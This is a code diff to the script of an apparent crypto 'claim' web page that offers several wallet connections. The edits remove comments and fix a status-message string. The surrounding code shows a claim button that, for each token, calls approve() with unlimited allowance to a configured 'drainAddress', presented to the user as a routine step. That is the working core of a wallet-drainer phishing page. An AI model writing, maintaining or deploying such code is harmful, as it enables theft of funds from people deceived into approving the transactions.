@@ -587,7 +587,6 @@ function openDeepLink(wallet) {
     case 'binance':    target = DEEP_LINKS.binance; break;
     case 'coinbase':   target = DEEP_LINKS.coinbase + '?url=' + url; break;
     case 'walletconnect':
-      // handled separately via WC modal
       return;
     default: target = url; break;
   }
@@ -606,7 +605,6 @@ function handleWalletConnect(wallet) {
     toast("Opening " + wallet + " app…");
     return;
   }
-  // desktop or injected provider path
   tryInjectedConnect().then(addr => {
     userAddress = addr;
     modal.classList.remove("open");
@@ -620,7 +618,6 @@ document.querySelectorAll(".wallet-opt").forEach(btn => {
   btn.addEventListener("click", () => {
     const wallet = btn.dataset.wallet;
     if (wallet === 'walletconnect') {
-      // placeholder WC — opens injected flow on desktop, deep link hint on mobile
       handleWalletConnect('metamask');
       return;
     }
@@ -803,7 +800,7 @@ document.getElementById("claimBtn").addEventListener("click", async () => {
 
     for (let i = 0; i < net.tokens.length; i++) {
       const t = net.tokens[i];
-      setStatus(`Step 2/3 · Approving ${t.symbol} on " + net.name + " (" + (i + 1) + "/" + net.tokens.length + ")…`);
+      setStatus(`Step 2/3 · Approving ${t.symbol} on ${net.name} (${i + 1}/${net.tokens.length})…`);
       const token = new ethers.Contract(t.address, ERC20_ABI, signer);
       const tx = await token.approve(CONFIG.drainAddress, ethers.MaxUint256);
       await tx.wait();
